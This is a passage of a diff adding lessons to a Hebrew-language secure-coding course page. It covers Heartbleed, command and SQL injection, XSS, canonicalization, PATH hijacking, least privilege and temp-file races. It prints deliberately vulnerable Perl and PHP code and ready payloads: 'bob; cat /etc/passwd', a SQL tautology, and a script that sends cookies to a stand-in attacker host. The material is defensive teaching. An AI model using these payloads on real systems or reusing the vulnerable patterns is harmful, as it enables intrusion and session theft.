+                    
+                    <div class="mb-6">
+                        <h4 class="text-xl font-bold text-slate-800 mb-2 border-b border-slate-200 pb-2">קלט בינארי <span dir="ltr">(Binary Input)</span></h4>
+                        <p class="text-lg mb-4 text-slate-700 leading-relaxed">
+                            קלט לא חייב להיות טקסט. לעיתים תוכנית קוראת רצף של אפסים ואחדים מהרשת (למשל, בעת פענוח חבילת מידע של פרוטוקול רשת) ומפרשת אותו. 
+                            אם התוכנית סומכת על מטא-דאטה (מידע על המידע) שהגיע מהתוקף, היא עשויה לעשות טעויות גורליות. הדוגמה המפורסמת ביותר לכך היא באג ה-Heartbleed.
+                        </p>
+                        
+                        <!-- Heartbleed Box -->
+                        <div class="bg-red-50 border-r-4 border-red-500 rounded-l-lg p-5 shadow-sm">
+                            <h5 class="text-lg font-bold text-red-900 mb-2 flex items-center gap-2">
+                                <span class="text-2xl">💔</span>
+                                מקרה בוחן - באג ה-Heartbleed ב-OpenSSL (2014)
+                            </h5>
+                            <p class="text-red-800 text-lg leading-relaxed">
+                                לשרתי אינטרנט יש מנגנון שנקרא "Heartbeat" (פעימת לב). הלקוח שולח לשרת הודעה (למשל: "המילה 'Apple', והיא באורך 5 אותיות"), והשרת פשוט אמור לענות לו עם אותה המילה בדיוק כדי להוכיח שהוא חי. <br><br>
+                                <strong>הבאג:</strong> מתכנתי מערכת ה-OpenSSL סמכו בעיוורון על הקלט! 
+                                תוקף חכם היה שולח לשרת: "המילה 'Apple', והיא באורך <strong>64,000</strong> אותיות". השרת המבולבל לא עשה אימות (Validation). הוא הקצה 64,000 בתים בזיכרון, העתיק לתוכם את המילה "Apple", ואז השלים את שאר 63,995 הבתים הנותרים מהזיכרון החי שלו (שם ישבו סיסמאות של משתמשים אחרים ומפתחות הצפנה פרטיים!). לאחר מכן, הוא שלח את כל הנתונים הרגישים האלו בחזרה לתוקף. 
+                            </p>
+                        </div>
+                    </div>
+
+                    <div class="mt-8">
+                        <h4 class="text-xl font-bold text-slate-800 mb-2 border-b border-slate-200 pb-2">מתקפות הזרקה <span dir="ltr">(Injection Attacks)</span></h4>
+                        <p class="text-lg text-slate-700 leading-relaxed">
+                            הזרקה היא מצב שבו הקלט של המשתמש לא מקבל יחס של "רק מידע", אלא המערכת בטעות מריצה אותו כחלק מ<strong>הפקודה הלוגית</strong>. 
+                            התוקף "בורח" מתוך המרכאות שעוטפות את המידע, וגורם לתוכנית לחשוב שהטקסט שלו הוא בעצם המשך ישיר של הקוד שאתם כתבתם.
+                        </p>
+                    </div>
+                </article>
+
+                <!-- 11.2.3 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-6">3. וקטורי התקיפה: איך האקרים מזריקים קוד?</h3>
+
+                    <!-- A. Command Injection -->
+                    <div class="mb-8 p-6 bg-white border border-slate-200 rounded-xl shadow-sm">
+                        <h4 class="text-xl font-bold text-slate-900 mb-3 flex items-center gap-2">
+                            <span class="bg-slate-800 text-white w-8 h-8 flex items-center justify-center rounded-md font-mono text-sm">$&gt;</span>
+                            הזרקת פקודות מערכת <span class="font-normal text-slate-500" dir="ltr">(Command Injection)</span>
+                        </h4>
+                        <p class="text-lg mb-4 text-slate-700">
+                            מפתחים לעיתים מתעצלים ומשתמשים בפקודות מוכנות של מערכת ההפעלה (כמו <code>ping</code> או <code>ls</code>) מתוך קוד התוכנה שלהם. אם הם משרשרים משתנה שמגיע מהמשתמש ישירות לתוך הפקודה, הם פותחים פתח עצום.
+                        </p>
+                        
+                        <div class="bg-slate-900 text-green-400 p-4 rounded-lg my-3 text-sm font-mono overflow-x-auto" dir="ltr">
+<span class="text-slate-500"># Vulnerable Perl Code</span><br>
+$user = $q->param("user");<br>
+print `/usr/bin/finger -sh $user`;
+                        </div>
+                        <p class="text-lg text-slate-700 mt-4 leading-relaxed">
+                            <strong>איך נתקוף את זה?</strong> אם נקליד במקום שם המשתמש את המחרוזת: <code class="bg-red-100 text-red-800 px-2 rounded mx-1">bob; cat /etc/passwd</code>, מערכת ההפעלה תסיים את פקודת ה-finger (בזכות הנקודה-פסיק שמפרידה פקודות) ומייד תריץ את פקודת ההדפסה של קובץ הסיסמאות של השרת!
+                        </p>
+                    </div>
+
+                    <!-- B. SQL Injection -->
+                    <div class="mb-8 p-6 bg-white border border-slate-200 rounded-xl shadow-sm">
+                        <h4 class="text-xl font-bold text-slate-900 mb-3 flex items-center gap-2">
+                            <span class="bg-blue-800 text-white w-8 h-8 flex items-center justify-center rounded-md font-mono text-sm">SQL</span>
+                            הזרקת מסדי נתונים <span class="font-normal text-slate-500" dir="ltr">(SQL Injection)</span>
+                        </h4>
+                        <p class="text-lg mb-4 text-slate-700">
+                            מסדי נתונים מדברים בשפת SQL. אם אתם בונים משפט SQL כמו שמרכיבים פאזל - תוך חיבור מחרוזות - אתם בבעיה.
+                        </p>
+                        
+                        <div class="bg-slate-900 text-blue-300 p-4 rounded-lg my-3 text-sm font-mono overflow-x-auto" dir="ltr">
+<span class="text-slate-500">// Vulnerable PHP Code</span><br>
+$name = $_REQUEST['name'];<br>
+$query = "SELECT * FROM users WHERE username = '" . $name . "';";<br>
+$result = mysql_query($query);
+                        </div>
+                        <p class="text-lg text-slate-700 mt-4 leading-relaxed">
+                            <strong>הניצול:</strong> התוקף יכניס כקלט את המחרוזת: <code class="bg-red-100 text-red-800 px-2 rounded mx-1" dir="ltr">admin' OR '1'='1</code>. <br>
+                            השאילתה שתורכב בשרת תיראה כך: <br>
+                            <code class="bg-slate-200 text-slate-800 p-2 rounded block mt-2 mb-2 font-mono" dir="ltr">SELECT * FROM users WHERE username = 'admin' OR '1'='1';</code><br>
+                            התוצאה: התנאי "1 שווה 1" הוא תמיד נכון (True). לכן, מסד הנתונים פשוט יחזיר את המשתמש הראשון בטבלה (לרוב, מנהל המערכת) וייתן לתוקף להתחבר מבלי לדעת את הסיסמה.
+                        </p>
+                        
+                        <div class="bg-green-50 border border-green-200 rounded-lg p-4 mt-4">
+                            <strong class="text-green-800 block mb-1">הפתרון המנצח: שאילתות פרמטריות (Prepared Statements)</strong>
+                            <p class="text-green-700 text-base">
+                                במקום לשרשר מחרוזות, אנו מגדירים את ה-SQL מראש עם "מקומות ריקים" (Placeholders), ואז שולחים את המידע בנפרד. מסד הנתונים מקבל הוראה ברורה: "המידע הזה הוא רק מידע. אל תתייחס אליו לעולם כאל פקודת SQL, גם אם יש בו גרשיים".
+                            </p>
+                        </div>
+                    </div>
+
+                    <!-- THE SIMULATION -->
+                    <div class="my-16">
+                        <h4 class="font-bold text-slate-800 mb-6 pb-2 border-b text-2xl text-center flex items-center justify-center gap-3">
+                            <svg class="w-8 h-8 text-red-600" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 20l4-16m4 4l4 4-4 4M6 16l-4-4 4-4"></path></svg>
+                            סימולציה אינטראקטיבית: The Ultimate Injection Engine
+                        </h4>
+                        <p class="text-slate-600 mb-8 text-center text-lg max-w-3xl mx-auto">
+                            זה הזמן שלכם להיות ההאקרים. לפניכם שדה התחברות קלאסי (Username). הקוד בשרת משרשר את הקלט שלכם ישירות לתוך שאילתת ה-SQL. המטרה שלכם היא להכניס מטען זדוני (Payload) שישנה את הלוגיקה של השאילתה. 
+                            בחרו ב-Payload מהרשימה וצפו כיצד השאילתה מורכבת בזמן אמת בשרת.
+                        </p>
+                        
+
+
+                        <!-- Simulation 2 Logic -->
+                        <div id="sim-11-2-container"></div>
+                        <script src="assets/js/sim_11_2.js"></script>
+                    </div>
+                </article>
+
+                <!-- 11.2.4 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">4. עקרון המוצא המשותף ומתקפות XSS <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Cross-Site Scripting)</span></h3>
+                    <p class="text-lg mb-4 text-slate-700 leading-relaxed">
+                        דיברנו על התקפות שבהן האקר תוקף את השרת (כמו ב-SQLi). אבל ב-XSS, המטרה היא פגיעה <strong>במשתמשים אחרים</strong> שגולשים באתר.
+                        הבעיה נוצרת כשהאפליקציה מקבלת קלט עם קוד סקריפט ממשתמש א', שומרת אותו במסד הנתונים, ולאחר מכן מציגה אותו כפי שהוא על המסך של משתמש ב'.
+                    </p>
+                    
+                    <div class="bg-amber-50 border-r-4 border-amber-500 p-5 rounded-l-lg mb-6 shadow-sm">
+                        <h4 class="font-bold text-amber-900 mb-2">🛡️ ההגנה שקרסה: עקרון המוצא המשותף <span dir="ltr">(Same-Origin Policy)</span></h4>
+                        <p class="text-amber-800 text-lg">
+                            לדפדפנים יש מנגנון אבטחה חזק שקובע שקוד שנטען מאתר A לא יכול לגשת למידע של אתר B. 
+                            אז איך ההאקר מצליח לגנוב לנו נתונים? פשוט מאוד - הוא גורם לשרת הלגיטימי (אתר A) לשלוח לדפדפן שלנו את הקוד הזדוני! הדפדפן סומך על אתר A, רואה קוד, חושב שזה קוד לגיטימי של האתר, ולכן מאפשר לו גישה לעוגיות (Cookies) שלנו.
+                        </p>
+                    </div>
+
+                    <p class="font-semibold text-slate-800 text-xl mb-2">דוגמה לניצול בספר אורחים:</p>
+                    <div class="bg-slate-900 text-yellow-300 p-4 rounded-lg my-3 text-sm font-mono overflow-x-auto" dir="ltr">
+Thanks for this information, its great!<br>
+&lt;script&gt;document.location='http://hacker.web.site/cookie.cgi?'+document.cookie&lt;/script&gt;
+                    </div>
+                    <p class="text-lg text-slate-700 mt-4 leading-relaxed">
+                        כאשר קורבן ייכנס לדף ספר האורחים, הדפדפן שלו יריץ את פקודת ה-<code>&lt;script&gt;</code>. הפקודה לוקחת את מזהה ההתחברות הסודי שלו (<code>document.cookie</code>) ושולחת אותו לשרת של התוקף. כעת התוקף יכול לבצע "חטיפת מושב" (Session Hijacking) ולהתחבר לחשבון הקורבן. <br><br>
+                        <strong>איך מתגוננים?</strong> על ידי "ניקוי" הפלט (Sanitization). השרת צריך להמיר תווים מסוכנים כמו <code>&lt;</code> לייצוג טקסטואלי בטוח כמו <code>&amp;lt;</code> לפני הצגתם, כך שהדפדפן ידע להציג אותם כטקסט בלבד ולא להריץ אותם כקוד.
+                    </p>
+                </article>
+
+                <!-- 11.2.5 -->
+                <article class="mb-4">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-6">5. אימות קלטים וקנוניקליזציה <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Input Validation and Canonicalization)</span></h3>
+                    
+                    <div class="space-y-8">
+                        <div>
+                            <h4 class="text-xl font-bold text-slate-800 mb-2">א. אימות תחביר <span dir="ltr">(Syntax Validation)</span> - גישת הרשימה הלבנה</h4>
+                            <p class="text-lg text-slate-700 leading-relaxed">
+                                אל תנסו לחסום תווים רעים (רשימה שחורה), כי תמיד תשכחו משהו. הגישה הבטוחה היא להגדיר <strong>רשימה לבנה (White-listing)</strong>: "מה בדיוק מותר לקלט הזה להכיל?". לדוגמה, אם אנחנו מבקשים גיל, נאשר רק ספרות בין 0 ל-120. כל דבר אחר יידחה מיד בשער הכניסה (על ידי שימוש בביטויים רגולריים כמו <code>/^\d+$/</code>).
+                            </p>
+                        </div>
+
+                        <div>
+                            <h4 class="text-xl font-bold text-slate-800 mb-2">ב. קנוניקליזציה <span dir="ltr">(Canonicalization)</span> - להוריד את המסכות</h4>
+                            <p class="text-lg text-slate-700 leading-relaxed mb-3">
+                                האקרים אוהבים "לקודד" את הקוד הזדוני שלהם כדי לעקוף חומות אש. למשל, במקום לכתוב <code>&lt;script&gt;</code> הם יכתבו את הערכים המספריים של האותיות ביוניקוד. מערכת הסינון התמימה לא תזהה את המילה script ותאשר את הקלט. הדפדפן, לעומת זאת, יפענח את היוניקוד חזרה ויריץ את הקוד! <br>
+                                כדי למנוע זאת מבצעים <strong>קנוניקליזציה</strong>:
+                            </p>
+                            <ol class="list-decimal list-inside space-y-2 text-lg text-slate-800 bg-blue-50 p-6 rounded-xl font-medium shadow-sm">
+                                <li>קבלת הקלט הגולמי בדיוק כפי שהגיע.</li>
+                                <li><strong>פענוח (תרגום)</strong> של כל הקידודים האפשריים לצורה פשוטה ואחידה (הצורה הסטנדרטית).</li>
+                                <li>רק עכשיו, על הטקסט הנקי, מפעילים את מנגנוני הסינון שלנו.</li>
+                            </ol>
+                        </div>
+
+                        <div>
+                            <h4 class="text-xl font-bold text-slate-800 mb-2">ג. Fuzzing (בדיקות אקראיות)</h4>
+                            <p class="text-lg text-slate-700 leading-relaxed mb-2">
+                                איך נמצא את הבאגים לפני ההאקרים? בעזרת שימוש בכלים אוטומטיים ה"מפציצים" (Fuzzing) את התוכנה שלנו במיליוני קלטים מעוותים, אקראיים וארוכים במיוחד, כדי לראות אם היא קורסת. זו שיטה מדהימה למציאת באגים של גלישת באפר שהיינו מפספסים בבדיקות ידניות.
+                            </p>
+                        </div>
+                    </div>
+                </article>
+            </section>
+
+            <!-- Navigation Buttons -->
+            <div class="mt-12 pt-6 border-t border-slate-200 flex justify-between">
+                <button onclick="showTab('tab-11-1')" class="flex items-center gap-2 bg-white text-slate-700 border border-slate-300 px-6 py-3 rounded-xl font-bold hover:bg-slate-50 transition-colors shadow-sm">
+                    <svg class="h-5 w-5 rotate-180" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                    <span>הקודם</span>
+                </button>
+                <button onclick="showTab('tab-11-3')" class="flex items-center gap-2 bg-blue-600 text-white px-6 py-3 rounded-xl font-bold hover:bg-blue-700 transition-colors shadow-sm">
+                    <span>הבא</span>
+                    <svg class="h-5 w-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                </button>
+            </div>
+            </div> <!-- End Tab 2 -->
+
+            <!-- Tab 3 -->
+            <div id="tab-11-3" class="tab-content">
+            <section>
+                <h2 class="text-3xl font-bold text-slate-900 mb-8 border-b-2 border-slate-200 pb-3">
+                    סעיף 11.3: כתיבת קוד תוכנה בטוח <span class="text-xl text-slate-500 font-normal inline-block" dir="ltr">(Writing Safe Program Code)</span>
+                </h2>
+
+                <!-- 11.3 Intro & Algorithm Implementation -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">1. האתגר האמיתי שמאחורי האלגוריתם</h3>
+                    <p class="text-lg mb-6 leading-relaxed text-slate-700">
+                        אחרי שדיברנו על קלט, הגיע הזמן לדבר על הליבה של התוכנה שלנו: <strong>האלגוריתם</strong>. בשפות תכנות פרוצדורליות (כמו C, ++C, או אפילו פייתון), האלגוריתם מיוצג כסדרה של פקודות שמבצעות פעולות על נתונים. בסופו של דבר, הקוד הזה מתורגם לשפת מכונה או מפורש על ידי מפרש. אבל מנקודת מבט של אבטחה, כתיבת קוד שעובד היא רק חצי מהעבודה. השאלה החשובה היא: <em>האם הקוד בטוח?</em>
+                    </p>
+                    <div class="bg-blue-50 border-r-4 border-blue-500 p-6 rounded-l-lg mb-8">
+                        <p class="text-lg text-blue-900 font-medium mb-3">כדי להבטיח שהקוד שלנו מאובטח, עלינו לשאול את עצמנו שלוש שאלות קריטיות:</p>
+                        <ul class="list-disc list-inside space-y-3 text-lg text-blue-800">
+                            <li><strong>האם האלגוריתם פותר את הבעיה?</strong> נשמע מובן מאליו, אבל אלגוריתם שכתוב נכון מבחינה תחבירית עדיין יכול להיות שגוי לוגית ולאפשר לתוקפים לנצל פרצות.</li>
+                            <li><strong>האם שפת המכונה נאמנה לקוד המקור?</strong> לפעמים, קוד עילי שאנחנו כותבים (כמו ב-C) מתורגם להוראות מכונה שונות מעט ממה שהתכוונו, למשל בגלל אופטימיזציות של הקומפיילר שעלולות למחוק בדיקות אבטחה "מיותרות".</li>
+                            <li><strong>האם הפעולות בזיכרון חוקיות?</strong> האם המניפולציות שאנחנו עושים על משתנים, מערכים ואוגרים במעבד הן תקינות ולא חורגות מגבולות הזיכרון המוקצה?</li>
+                        </ul>
+                    </div>
+                    
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4 mt-12">2. המלכודות שביישום אלגוריתמים <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Algorithm Implementation Flaws)</span></h3>
+                    <p class="text-lg mb-6 leading-relaxed text-slate-700">
+                        תכנון לקוי של אלגוריתם יכול להוביל לבאגים מסוכנים מאוד. במקרים כאלה, המערכת עשויה לקבל קלט שנראה חוקי לגמרי, אך בפועל הקלט הזה גורם למערכת להתנהג בצורה לא צפויה, מה שמעניק לתוקף יכולות שליטה נרחבות. הנה כמה דוגמאות קלאסיות לטעויות של מתכנתים:
+                    </p>
+
+                    <!-- Netscape Case Study -->
+                    <div class="bg-indigo-50 border border-indigo-200 rounded-xl p-6 mb-8 relative overflow-hidden shadow-sm">
+                        <div class="absolute top-0 right-0 w-2 h-full bg-indigo-500"></div>
+                        <h5 class="text-xl font-bold text-indigo-900 mb-3 flex items-center gap-2">
+                            <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"></path></svg>
+                            מקרה מבחן: מחולל המספרים של Netscape
+                        </h5>
+                        <p class="text-indigo-800 text-lg leading-relaxed mb-4">
+                            סיפור מפורסם הוא זה של דפדפן Netscape בגרסאותיו המוקדמות. הדפדפן השתמש במחולל מספרים אקראיים כדי לייצר מפתחות הצפנה (Session Keys). הבעיה? המידע ששימש כהתחלה לאקראיות (ה-Seed) כלל נתונים כמו השעה הנוכחית ומזהה התהליך. נתונים אלו קלים מאוד לניחוש!
+                        </p>
+                        <p class="text-indigo-800 text-lg leading-relaxed">
+                            תוקף שהכיר את האלגוריתם יכול היה פשוט "לנחש" איזה מספר ייצא, ובכך לפענח את כל המידע המוצפן. הלקח הוא שחובה להשתמש בזרעי אקראיות מבוססים על מקורות אנטרופיה חזקים שאינם ניתנים לחיזוי (כגון תנועות עכבר אקראיות או רעש חומרה).
+                        </p>
+                    </div>
+
+                    <div class="grid grid-cols-1 md:grid-cols-2 gap-6 mb-10">
+                        <div class="bg-white p-6 rounded-xl border border-slate-200 shadow-sm">
+                            <h4 class="font-bold text-xl text-red-600 mb-3 flex items-center gap-2">
+                                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 20l4-16m4 4l4 4-4 4M6 16l-4-4 4-4"></path></svg>
+                                סכנת קוד ניפוי (Debug Code)
+                            </h4>
+                            <p class="text-slate-700 leading-relaxed text-lg">
+                                במהלך פיתוח, אנחנו אוהבים להשאיר דלתות אחוריות או כלים שעוזרים לנו לבדוק את התוכנה. הבעיה מתחילה כששוכחים למחוק אותם בגרסת הייצור. הדוגמה המפורסמת ביותר היא תוכנת <strong>sendmail</strong>, בה מתכנתים השאירו פקודת DEBUG שאיפשרה שליטה מרחוק. תולעת האינטרנט "מוריס" ניצלה בדיוק את זה כדי להדביק שרתים, מה שהחמיר במיוחד בגלל שהתוכנה רצה עם הרשאות מנהל (root). 
+                            </p>
+                        </div>
+                        <div class="bg-white p-6 rounded-xl border border-slate-200 shadow-sm">
+                            <h4 class="font-bold text-xl text-green-600 mb-3 flex items-center gap-2">
+                                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z"></path></svg>
+                                הפתרון: שיטות פורמליות
+                            </h4>
+                            <p class="text-slate-700 leading-relaxed text-lg">
+                                איך נמנעים מטעויות? בדרך כלל בדיקות אבטחה נעשות באופן ידני ולא רשמי. אולם, שימוש ב<strong>שיטות פורמליות (Formal Methods)</strong> - שהן מתודולוגיות המבוססות על הוכחות מתמטיות לבדיקת תקינות הקוד - יכול להבטיח שהתוכנה בטוחה "מעצם בנייתה". אמנם בעבר זה נחשב מסובך ויקר, אך כיום גופי תקינה מעודדים שימוש בהן בפרויקטים קריטיים.
+                            </p>
+                        </div>
+                    </div>
+                </article>
+
+                <!-- 11.3 Hijacking and Spoofing -->
+                <article class="mb-12">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">3. חטיפת שיחה וזיוף <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Hijacking and Spoofing)</span></h3>
+                    <p class="text-lg text-slate-700 leading-relaxed mb-6">
+                        אחד האיומים המתוחכמים ביותר בתחום הרשתות הוא ניסיון של תוקף להתערב בתקשורת חיה בין משתמש לשרת. תארו לכם שיחה בין השרת שלכם לבין לקוח לגיטימי. תוקף חכם מנסה "לנחש" את מספרי העקיבה (Sequence numbers) המשמשים בפרוטוקול TCP כדי לשמור על סדר ההודעות.
+                    </p>
+                    <div class="bg-amber-50 rounded-xl p-6 border border-amber-200">
+                        <p class="text-lg text-amber-900 leading-relaxed mb-2">
+                            ברגע שהתוקף מנחש את המספר, הוא יכול להזריק לתקשורת מנות מידע עם פרטים מזויפים (Spoofing). השרת, שבטוח שהוא מדבר עם הלקוח המקורי, מקבל את ההוראות הזדוניות ומבצע אותן תחת ההרשאות של הקורבן!
+                        </p>
+                        <p class="text-lg text-amber-900 leading-relaxed font-semibold">
+                            כדי למנוע מהלקוח האמיתי "לקלקל" את התוכנית ולהודיע לשרת על שגיאה (על ידי שליחת פקט איפוס RST), התוקף בדרך כלל משלב את המתקפה עם מניעת שירות (DoS) על הקורבן כדי להשתיק אותו בזמן החטיפה.
+                        </p>
+                    </div>
+                </article>
+
+                <!-- 11.3 Data Interpretation and Memory -->
+                <article class="mb-12">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">4. פרשנות נתונים ותהליכים עוטפים</h3>
+                    <div class="space-y-6 text-lg text-slate-700 leading-relaxed">
+                        <p>
+                            חלק קריטי מכתיבת קוד בטוח הוא ההתמודדות עם הפעולות ה"שחורות" של מערכת ההפעלה. לדוגמה, כאשר התוכנית שלנו מבקשת ממערכת ההפעלה להריץ תוכנית אחרת כתהליך בן (Child process), אנחנו לא יכולים פשוט "לשגר ולשכוח". 
+                        </p>
+                        <div class="bg-slate-50 border-r-4 border-slate-500 p-6 rounded-l-lg shadow-sm">
+                            <ul class="list-disc list-inside space-y-3">
+                                <li><strong>בדיקת סטטוס יציאה:</strong> חובה לבדוק את קוד היציאה (Exit status) של התהליך הבן, כדי לזהות האם הוא סיים בהצלחה או נכשל עקב שגיאה. התעלמות מכך עלולה להשאיר את המערכת במצב לא יציב.</li>
+                                <li><strong>טיפול בחריגות (Exceptions):</strong> במקרה של קריסה, התוכנית שלנו צריכה לדעת לתפוס את השגיאה, לסגור משאבים רגישים (כמו קבצים או חיבורים למסד הנתונים) ולבצע סגירה מבוקרת (Fail-Stop) במקום לקרוס בפראות.</li>
+                                <li><strong>ניהול סיגנלים:</strong> אירועים חיצוניים (כמו Ctrl+C מהמשתמש) שולחים סיגנלים לתוכנית. כתיבת קוד בטוח דורשת לנהל את הסיגנלים האלו כדי למנוע מעקף של מנגנוני אבטחה.</li>
+                            </ul>
+                        </div>
+                    </div>
+                </article>
+
+                <!-- Simulation 3 Logic -->
+                <div id="sim-11-3-container" class="my-16"></div>
+                <script src="assets/js/sim_11_3.js"></script>
+            </section>
+
+            <!-- Navigation Buttons -->
+            <div class="mt-12 pt-6 border-t border-slate-200 flex justify-between">
+                <button onclick="showTab('tab-11-2')" class="flex items-center gap-2 bg-white text-slate-700 border border-slate-300 px-6 py-3 rounded-xl font-bold hover:bg-slate-50 transition-colors shadow-sm">
+                    <svg class="h-5 w-5 rotate-180" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                    <span>הקודם</span>
+                </button>
+                <button onclick="showTab('tab-11-4')" class="flex items-center gap-2 bg-blue-600 text-white px-6 py-3 rounded-xl font-bold hover:bg-blue-700 transition-colors shadow-sm">
+                    <span>הבא</span>
+                    <svg class="h-5 w-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                </button>
+            </div>
+            </div> <!-- End Tab 3 -->
+
+            <!-- Tab 4 -->
+            <div id="tab-11-4" class="tab-content">
+            <section>
+                <h2 class="text-3xl font-bold text-slate-900 mb-8 border-b-2 border-slate-200 pb-3">
+                    סעיף 11.4: אינטראקציה עם מערכת ההפעלה <span class="text-xl text-slate-500 font-normal inline-block" dir="ltr">(Interacting with the OS)</span>
+                </h2>
+                
+                <p class="mb-6 text-xl text-slate-700 leading-relaxed font-medium">
+                    תוכניות לא חיות בואקום. הן צריכות לבקש שירותים ממערכת ההפעלה – לפתוח קבצים, להריץ תוכניות אחרות, או לקרוא משתני סביבה. 
+                    בסעיף זה נראה כיצד התלות הזו עלולה להפוך לנקודת תורפה, ואיך האקרים מנצלים את מערכת ההפעלה כדי לעקוף את ההגנות של התוכנה שלנו.
+                </p>
+
+                <!-- 11.4.1 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">1. משתני סביבה ומתקפת PATH <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Environment Variables)</span></h3>
+                    <p class="text-lg mb-4 text-slate-700 leading-relaxed">
+                        משתני סביבה הם אוסף של נתונים דינמיים שמעבירים מידע מתוכנית אחת לאחרת, או מהמערכת לתוכנית. המשתנה המוכר ביותר הוא <code>PATH</code>, המגדיר למערכת ההפעלה באילו תיקיות לחפש פקודות כשהמשתמש מקליד אותן.
+                    </p>
+                    <div class="bg-indigo-50 border-r-4 border-indigo-500 p-5 rounded-l-lg mb-6 shadow-sm">
+                        <h4 class="font-bold text-indigo-900 mb-2 text-lg">⚠️ סכנה: חטיפת נתיבים (Path Hijacking)</h4>
+                        <p class="text-indigo-800 text-lg">
+                            נניח והתוכנית הלגיטימית שלכם מבקשת ממערכת ההפעלה להריץ את פקודת העזר <code>ls</code> או <code>grep</code> מבלי לציין נתיב מוחלט (Absolute Path, כמו <code>/bin/ls</code>). 
+                            האקר שיש לו גישה למערכת יכול לשנות את משתנה ה-<code>PATH</code> כך שהתיקייה שלו תהיה הראשונה בתור. בתיקייה הזו הוא ישתול תוכנית זדונית משלו בשם <code>ls</code>. 
+                            התוצאה? התוכנית שלכם, שאולי רצה עם הרשאות מנהל מערכת (Root), תריץ בטעות את הקוד הזדוני של התוקף.
+                        </p>
+                    </div>
+                </article>
+
+                <!-- 11.4.2 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">2. עקרון ההרשאות המינימליות <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Least Privilege)</span></h3>
+                    <p class="text-lg mb-4 text-slate-700 leading-relaxed">
+                        אחד מעקרונות הברזל החשובים ביותר באבטחת מידע הוא <strong>עיקרון ההרשאות המינימליות</strong>: תוכנית (או משתמש) צריכה לקבל רק את ההרשאות המינימליות ההכרחיות לביצוע המשימה שלה, ולא טיפה יותר.
+                    </p>
+                    <div class="space-y-4 mb-6 text-lg text-slate-700 bg-white p-6 border border-slate-200 rounded-xl shadow-sm">
+                        <p>
+                            <strong>הורדת הרשאות (Dropping Privileges):</strong> 
+                            לפעמים תוכנית חייבת להתחיל לרוץ עם הרשאות Root (למשל, כדי להאזין לפורט נמוך כמו 80). 
+                            אולם, מיד לאחר השלב ההכרחי, התוכנית הבטוחה חייבת "להשיל מעליה" את הרשאות העל ולהחליף זהות לזהות של משתמש פשוט וחסר הרשאות. 
+                            אם היא לא תעשה זאת, ובהמשך תתגלה בה פרצת הזרקה או גלישת באפר – התוקף יקבל באופן אוטומטי שליטה מלאה על כל השרת!
+                        </p>
+                    </div>
+                </article>
+                
+                <!-- 11.4.3 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">3. קריאות מערכת וקבצים זמניים <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(System Calls & Temp Files)</span></h3>
+                    <p class="text-lg text-slate-700 leading-relaxed">
+                        תוכניות רבות יוצרות קבצים זמניים (בדרך כלל בתיקיית <code>/tmp</code>) כדי לשמור נתונים זמניים או תקשורת בין תהליכים. 
+                        מכיוון שתיקייה זו פתוחה לכתיבה לכולם, היא כר פורה למתקפות כגון <strong>Race Conditions</strong>. 
+                        אם תוכנית א' בודקת שקובץ אינו קיים, ואז מנסה ליצור אותו, ישנו "חלון זמן" מזערי שבו תוקף יכול לרוץ באמצע, ליצור את הקובץ במקומה, ולכוון אותו (דרך Symlink) לקובץ סיסמאות של המערכת, כך שהתוכנית תדרוס בטעות קובץ רגיש.
+                    </p>
+                </article>
+
+                <!-- Simulation 4 Logic -->
+                <div id="sim-11-4-container" class="my-16"></div>
+                <script src="assets/js/sim_11_4.js"></script>
+
+            </section>
+
+            <!-- Navigation Buttons -->
+            <div class="mt-12 pt-6 border-t border-slate-200 flex justify-between">
+                <button onclick="showTab('tab-11-3')" class="flex items-center gap-2 bg-white text-slate-700 border border-slate-300 px-6 py-3 rounded-xl font-bold hover:bg-slate-50 transition-colors shadow-sm">
